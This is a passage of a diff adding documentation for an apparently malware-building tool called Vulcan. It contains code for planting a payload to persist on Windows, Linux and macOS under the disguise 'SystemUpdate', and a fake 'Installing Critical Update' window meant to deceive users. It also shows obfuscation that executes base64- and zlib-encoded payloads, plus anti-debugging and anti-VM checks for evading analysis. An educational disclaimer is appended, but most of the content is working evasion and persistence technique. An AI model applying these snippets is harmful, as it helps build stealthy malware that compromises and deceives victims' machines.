+subkey = "Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+with winreg.OpenKey(key, subkey, 0, winreg.KEY_WRITE) as registry_key:
+    winreg.SetValueEx(registry_key, "SystemUpdate", 0, winreg.REG_SZ, exe_path)
+```
+
+**Startup Folder**:
+```python
+startup_folder = os.path.join(
+    os.environ["ProgramData"],
+    "Microsoft", "Windows", "Start Menu", "Programs", "StartUp"
+)
+shutil.copy2(exe_path, os.path.join(startup_folder, "SystemUpdate.exe"))
+```
+
+**WMI Event Subscription** (PowerShell):
+```powershell
+$filter = Set-WmiInstance -Class __EventFilter -Namespace "root\subscription" ...
+$consumer = Set-WmiInstance -Class CommandLineEventConsumer ...
+$binding = Set-WmiInstance -Class __FilterToConsumerBinding ...
+```
+
+**Scheduled Task**:
+```bash
+schtasks /create /tn "SystemUpdate" /tr "C:\path\to\payload.exe" /sc onlogon
+```
+
+#### Linux
+
+**Cron Job**:
+```bash
+@reboot /path/to/payload > /dev/null 2>&1
+```
+
+**Systemd Service**:
+```ini
+[Unit]
+Description=System Update Service
+After=network.target
+
+[Service]
+Type=simple
+ExecStart=/path/to/payload
+Restart=on-failure
+
+[Install]
+WantedBy=multi-user.target
+```
+
+**Init.d Script**:
+```bash
+#!/bin/bash
+# chkconfig: 35 80 20
+# description: System Update Service
+```
+
+**Profile Modification**:
+```bash
+echo '/path/to/payload &' >> /etc/profile.d/system-update.sh
+```
+
+#### macOS
+
+**LaunchAgent** (plist):
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN">
+<plist version="1.0">
+<dict>
+    <key>Label</key>
+    <string>com.system.update</string>
+    <key>ProgramArguments</key>
+    <array><string>/path/to/payload</string></array>
+    <key>RunAtLoad</key>
+    <true/>
+</dict>
+</plist>
+```
+
+**Login Items** (AppleScript):
+```applescript
+tell application "System Events"
+    make login item at end with properties {path:"/path/to/payload"}
+end tell
+```
+
+### Fake GUI Implementation
+
+Cross-platform implementation using Tkinter:
+
+```python
+import tkinter as tk
+
+root = tk.Tk()
+root.title("System Update")
+root.geometry('300x150')
+root.resizable(False, False)
+
+label = tk.Label(root, text="Installing Critical Update...", font=("Arial", 10, "bold"))
+label.pack(pady=20)
+
+status = tk.Label(root, text="Please wait...", font=("Arial", 8))
+status.pack(pady=5)
+
+root.after(3000, root.destroy)  # Close after 3 seconds
+root.mainloop()
+```
+
+**Platform-Specific Fallbacks**:
+- **Linux**: Checks for X11 display, falls back to terminal messages
+- **macOS**: Uses native Tkinter support
+- **Windows**: Full GUI support
+
+### Obfuscation Levels
+
+**Level 1 - Basic**: Variable/function renaming
+```python
+def _a1b2c3(): pass  # Original: def execute_payload()
+```
+
+**Level 2 - Intermediate**: Enhanced renaming + whitespace removal
+
+**Level 3 - Advanced**: Hex encoding
+```python
+"\x68\x65\x6c\x6c\x6f"  # "hello"
+```
+
+**Level 4 - Professional**: Base64 encoding
+```python
+import base64
+exec(base64.b64decode("aW1wb3J0IG9z"))
+```
+
+**Level 5 - Military Grade**: Compression + Base64
+```python
+import zlib, base64
+exec(zlib.decompress(base64.b64decode("...")))
+```
+
+### Anti-Analysis Techniques
+
+**Anti-Debugging**:
+```python
+def check_debugger():
+    debuggers = ['gdb', 'lldb', 'strace', 'ltrace']
+    for debugger in debuggers:
+        if os.system(f'pgrep -f {debugger} > /dev/null 2>&1') == 0:
+            return True
+    return False
+```
+
+**Timing Checks**:
+```python
+start = time.time()
+time.sleep(0.1)
+if (time.time() - start) > 0.15:  # Debugger slowdown detected
+    sys.exit(0)
+```
+
+**Anti-VM Detection**:
+```python
+vm_indicators = ['/proc/vz', '/proc/xen', '/dev/virtio-ports']
+vm_vendors = ['vmware', 'virtualbox', 'qemu', 'kvm']
+vm_mac_prefixes = ['00:0c:29', '00:1c:14', '08:00:27', '00:50:56']
+```
+
+---
+
+## 📚 Educational Purpose
+
+### Learning Objectives
+
+Vulcan is designed to teach:
+
+1. **Malware Analysis Fundamentals**
+   - Understanding malware lifecycle
+   - Persistence mechanisms
+   - Evasion techniques
+
+2. **Cross-Platform Development**
+   - Platform-specific APIs
+   - OS detection and adaptation
+   - Multi-OS binary creation
+
+3. **Security Testing**
+   - Penetration testing methodologies
+   - Red team operations
+   - Security awareness training
+
+4. **Defensive Strategies**
+   - Malware detection techniques
+   - Endpoint protection
+   - Behavioral analysis
+
+### Use Cases
+
+- **Cybersecurity Training**: Hands-on malware analysis
+- **Penetration Testing**: Authorized security assessments
+- **Research**: Academic study of malware techniques
+- **Red Team Exercises**: Simulated attacks for defense testing
+- **Security Awareness**: Demonstrating attack vectors to stakeholders
+
+---
+
+## ⚖️ Legal Disclaimer
+
+### Important Notices
+
+**THIS TOOL IS FOR EDUCATIONAL PURPOSES ONLY**
+
+- ✅ **Authorized use**: Security research, penetration testing with permission, educational environments
+- ❌ **Unauthorized use**: Deploying without permission, real-world attacks, malicious intent
+
+### Legal Compliance
+
+Users must:
+1. Obtain **written authorization** before any security testing
+2. Comply with **local, state, and federal laws**
+3. Follow **ethical hacking guidelines** (SANS, EC-Council, etc.)
+4. Use only in **controlled environments** (labs, VMs, authorized networks)
+5. **Never deploy** on production systems without permission
+
+### Liability
+
+- The developers assume **NO LIABILITY** for misuse
+- Users are **solely responsible** for their actions
+- Unauthorized use may result in **criminal prosecution**
+- This tool is provided **"AS IS"** without warranty
+
+### Reporting
+
+If you discover vulnerabilities or have security concerns, please report responsibly to the repository maintainers.
+
+---
+
+## 🤝 Contributing
+
+Contributions are welcome! Please:
+
+1. Fork the repository
+2. Create a feature branch
+3. Submit a pull request with clear documentation
+4. Follow coding standards
+5. Include educational use cases
+
+---
+
+## 📧 Support
+
+- **Issues**: [GitHub Issues](https://github.com/Akshithsurya/Vulcan/issues)
+- **Discussions**: [GitHub Discussions](https://github.com/Akshithsurya/Vulcan/discussions)
+- **Documentation**: This wiki
+
+---
+
+## 📜 License
+
+Educational use only. See LICENSE file for details.
+
+---
+
+## 🔖 Version History
+
+**v7.9** (Current)
+- Cloudflare tunnel HTTPS delivery
+- Cross-platform auto-execution
+- Fake GUI social engineering
+- Enhanced multi-OS support
+- Fixed indentation issues
+- Improved error handling
+
+---
+
+**Built with ❤️ for cybersecurity education**
+
+*Remember: With great power comes great responsibility. Use this knowledge ethically.*
